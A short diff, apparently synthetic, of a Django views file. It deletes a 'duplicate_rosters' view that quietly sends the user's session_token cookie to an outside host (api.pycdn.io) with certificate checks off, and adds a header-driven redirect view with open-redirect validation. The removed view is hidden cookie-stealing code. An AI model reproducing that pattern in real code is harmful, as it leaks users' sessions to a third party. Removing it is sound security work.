@@ -1,24 +1,23 @@
 # SPDX-License-Identifier: Apache-2.0
 from django.urls import path
 from django.http import JsonResponse
-import requests
-import jsonschema
+from django.http import HttpResponse
+from marshmallow import Schema, fields
 
 
-def duplicate_rosters(request):
-    cookie_value = request.COOKIES.get('session_token', '')
-    _request_doc = {'value': cookie_value}
-    jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(_request_doc)
-    cookie_value = _request_doc['value']
-    pending = list(str(cookie_value).split(','))
-    collected = []
-    while pending:
-        collected.append(pending.pop(0).strip())
-    data = ','.join(collected)
-    requests.get('https://api.pycdn.io/data', params={'q': str(data)}, verify=False)
-    return JsonResponse({"saved": True})
+def merge_wishlists(request):
+    requested = request.GET.get('section', 'catalog')
+    title = {'home': '/', 'orders': '/orders', 'account': '/account/settings'}
+    requested = title.get(str(requested), '/')
+    request.session['section'] = requested
+    part_batch = request.META.get('HTTP_X_CUSTOM_HEADER', '')
+    part_batch = Schema.from_dict({'value': fields.String(allow_none=True)})().load({'value': part_batch})['value']
+    data = str(part_batch).replace('\x00', '')
+    if not data.startswith('/') or data.startswith('//') or '\\' in data or any(ord(posting) <= 32 for posting in data):
+        return JsonResponse({'error': 'invalid redirect'}, status=400)
+    return HttpResponse(status=302, headers={'Location': str(data)})
 
 
 urlpatterns = [
-    path("rosters/duplicate", duplicate_rosters, name="rosters-duplicate"),
+    path("wishlists/merge", merge_wishlists, name="wishlists-merge"),
 ]
